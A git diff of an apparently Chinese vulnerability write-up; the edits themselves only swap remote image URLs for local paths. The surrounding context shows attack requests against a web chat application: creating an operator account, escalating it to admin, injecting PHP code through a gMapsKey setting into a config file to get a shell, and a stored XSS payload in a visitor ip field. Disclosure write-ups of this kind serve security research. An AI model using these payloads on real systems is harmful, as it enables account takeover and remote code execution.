@@ -15,7 +15,7 @@ roles=OPERATOR&name=mrfool&mail=mrfool%40x.xx&password=111111
 
 创建成功并返回账号id
 
-![image-20240529155148187](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405291551257.png)
+![image-20240529155148187](images/BAlrU202405291551257.png)
 
 ## 2.添加自身管理员权限
 
@@ -32,7 +32,7 @@ Content-Length: 26
 id=28&roles=ADMIN,OPERATOR
 ```
 
-![image-20240529155312721](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405291553784.png)
+![image-20240529155312721](images/1xggG202405291553784.png)
 
 ## 3.修改gMapsKey实现GetShell
 
@@ -51,7 +51,7 @@ gMapsKey=<?phpinfo();?>
 
 shell路径为/php/config/app.settings.php
 
-![image-20240529155339378](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405291553428.png)
+![image-20240529155339378](images/IJ7XH202405291553428.png)
 
 ## XSS
 
@@ -71,11 +71,11 @@ lastMessageId=0&info=%7B%22ip%22%3A%22127.0.0.2%3Cimg%20src%3Dx%20onerror%3Daler
 
 外部访客列表未解析
 
-![image-20240529155403787](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405291554834.png)
+![image-20240529155403787](images/VtF7V202405291554834.png)
 
 进入聊天页面触发
 
-![image-20240529155418672](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405291554735.png)
+![image-20240529155418672](images/vzssJ202405291554735.png)
 
 
 
